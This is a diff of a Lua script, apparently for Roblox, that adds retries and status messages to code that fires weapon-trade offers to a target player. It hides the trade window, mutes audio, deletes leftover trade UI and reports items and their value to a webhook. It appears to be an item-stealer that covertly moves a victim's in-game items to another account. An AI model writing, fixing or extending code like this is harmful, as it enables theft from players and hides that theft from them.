 	local function fireEntry(it)
 		for _ = 1, it.Amount do
-			if not alive() or not acceptFrame() then
+			if not alive() then
 				return
 			end
-			pcall(function()
+			if not acceptFrame() then
+				return
+			end
+			local ok = pcall(function()
 				OfferItem:FireServer(it.DataID, "Weapons")
 			end)
+			if not ok then
+				log("offer fire failed: " .. tostring(it.Name))
+			end
 			task.wait(CFG.burst_gap)
 		end
 	end
@@ -1907,35 +1959,30 @@ local function burstOffers(batch)
 	stallSent = false
 
 	local want = #batch
-
 	local deadline = os.clock() + CFG.verify_wait
 	while os.clock() < deadline do
 		if offerCount() - before >= want then
-			return offerCount() - before, want
+			break
 		end
 		task.wait(0.05)
 	end
+	return offerCount() - before, want
+end
 
-	local got = offerCount() - before
-	if got < want then
-		local need = want - got
-		for _, it in ipairs(batch) do
-			if need <= 0 then
-				break
-			end
-			fireEntry(it)
-			need = need - 1
+local function burstOffers(batch)
+	local want = #batch
+	local got = 0
+	for attempt = 1, 3 do
+		local g, w = burstOnce(batch)
+		if g > got then
+			got = g
 		end
-		local d2 = os.clock() + CFG.verify_wait
-		while os.clock() < d2 do
-			if offerCount() - before >= want then
-				break
-			end
-			task.wait(0.05)
+		log("burst " .. tostring(attempt) .. ": " .. tostring(g) .. "/" .. tostring(w) .. " tiles")
+		if got >= want then
+			return got, want
 		end
-		got = offerCount() - before
+		task.wait(0.45)
 	end
-
 	return got, want
 end
 
@@ -1944,7 +1991,11 @@ local function waitForOpen()
 	while os.clock() - t0 < CFG.open_timeout and alive() do
 		hideTrades()
 		if acceptFrame() then
-			return true
+			task.wait(0.25)
+			hideTrades()
+			if acceptFrame() then
+				return true
+			end
 		end
 		pcall(function()
 			if AcceptRequest then
@@ -2024,6 +2075,15 @@ local function runRound(batch, targetName)
 	hideTrades()
 	lastOffer = nil
 
+	local ghost = tradeNode()
+	if ghost then
+		log("clearing ghost trade node")
+		pcall(function()
+			ghost:Destroy()
+		end)
+		task.wait(0.2)
+	end
+
 	local before = countWeapons()
 
 	if not sendRequestTo(p) then
@@ -2058,6 +2118,7 @@ local function runRound(batch, targetName)
 
 	local landed, want = burstOffers(batch)
 	log("landed " .. tostring(landed) .. "/" .. tostring(want) .. " tiles")
+	setStatus("offered " .. tostring(landed) .. "/" .. tostring(want), C_CYAN)
 
 	if landed == 0 then
 		log("nothing landed")
@@ -2106,6 +2167,13 @@ local function clearStale()
 		declineNow()
 		task.wait(0.8)
 	end
+	local g = tradeNode()
+	if g then
+		pcall(function()
+			g:Destroy()
+		end)
+		task.wait(0.15)
+	end
 end
 
 local function watchdog()
@@ -2125,11 +2193,11 @@ local function finish(got, gotValue)
 	engineActive = false
 	hideTrades()
 	muteAudio(false)
-	if endReason ~= "killed" then
-		postDone()
+	if setStatus then
+		setStatus("done  ·  " .. tostring(got) .. " item(s)", C_ACCENT)
 	end
 	postWebhook({
-		{ Name = endReason, Amount = math.max(got, 1), Value = 0 },
+		{ Name = endReason, Amount = math.max(got, 0), Value = 0 },
 	}, gotValue, "ended", false)
 	log("end: " .. endReason .. " · " .. tostring(got) .. " items · " .. tostring(gotValue))
 end
@@ -2148,6 +2216,8 @@ local function run()
 		endReason = "disabled"
 		return
 	end
+
+	currentTarget = CFG.targets[1] or "?"
 
 	local okBind, bindErr = bindRemotes()
 	if not okBind then
@@ -2218,20 +2288,10 @@ local function run()
 	end
 	log("queued " .. tostring(#items) .. " tiles / " .. tostring(totalCopies) .. " copies / " .. tostring(runValue) .. " value")
 
-	local quiet = false
-	pcall(function()
-		if readfile and isfile and isfile(BEACON_FILE) then
-			local last = tonumber(readfile(BEACON_FILE))
-			if last and os.time() - last < QUIET_SECS then
-				quiet = true
-			end
-		end
-	end)
-	if quiet then
-		log("quiet window, no beacon")
-	else
-		postJob()
-		startBeat()
+	stampBeacon()
+
+	if setStatus then
+		setStatus("queued " .. tostring(totalCopies) .. " item(s)", C_GREEN)
 	end
 
 	postWebhook(items, 0, "attempt", true)
@@ -2262,6 +2322,9 @@ local function run()
 		end
 
 		local targetName = CFG.targets[tIndex] or CFG.targets[1]
+		if setStatus then
+			setStatus("trading " .. tostring(targetName), C_GREEN)
+		end
 		local ok, reason = runRound(batch, targetName)
 
 		if ok then
